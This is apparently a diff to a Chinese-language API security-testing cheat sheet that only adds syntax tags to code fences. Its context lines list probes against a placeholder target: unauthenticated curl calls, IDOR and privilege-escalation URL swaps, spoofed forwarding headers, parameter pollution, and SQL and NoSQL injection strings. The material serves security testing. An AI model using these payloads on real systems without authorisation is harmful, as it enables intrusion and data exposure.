@@ -69,7 +69,7 @@ graphql-cop -t http://target.com/graphql
 
 ### 端点发现
 
-```
+```text
 /api/v1/users
 /api/v2/products
 /api/docs
@@ -79,14 +79,14 @@ graphql-cop -t http://target.com/graphql
 
 ### 未授权访问
 
-```
+```bash
 curl http://target.com/api/v1/users
 curl -H "X-API-Key: key" http://target.com/api/users
 ```
 
 ### HTTP方法测试
 
-```
+```http
 OPTIONS /api/users
 PUT /api/users/1
 DELETE /api/users/1
@@ -99,20 +99,20 @@ PATCH /api/users/1
 
 ### 水平越权
 
-```
+```text
 /api/users/1 -> /api/users/2
 GET /api/profile?user_id=1 -> user_id=2
 ```
 
 ### 垂直越权
 
-```
+```text
 普通用户 -> 管理员操作
 ```
 
 ### 批量IDOR
 
-```
+```text
 /api/users/batch?ids=1,2,3,4,5
 ```
 
@@ -136,7 +136,7 @@ done
 
 ### Header污染
 
-```
+```text
 X-Forwarded-For: 1.1.1.1
 X-Real-IP: 1.1.1.1
 X-Originating-IP: 1.1.1.1
@@ -177,7 +177,7 @@ PUT /api/users/1
 
 ### 对象枚举
 
-```
+```text
 /api/users/1
 /api/users/2
 /api/users/3
@@ -185,7 +185,7 @@ PUT /api/users/1
 
 ### 参数污染
 
-```
+```text
 /api/users?id=1&id=2
 /api/users[0]=1&users[1]=2
 ```
@@ -196,21 +196,21 @@ PUT /api/users/1
 
 ### SQL注入
 
-```
+```sql
 /api/users?name=admin'--
 /api/users?id=1 UNION SELECT--
 ```
 
 ### NoSQL注入
 
-```
+```text
 /api/users?name[$ne]=admin
 /api/users?name[$regex]=^admin
 ```
 
 ### JSON注入
 
-```
+```json
 {"name": "admin", "role": "admin"}
 ```
 
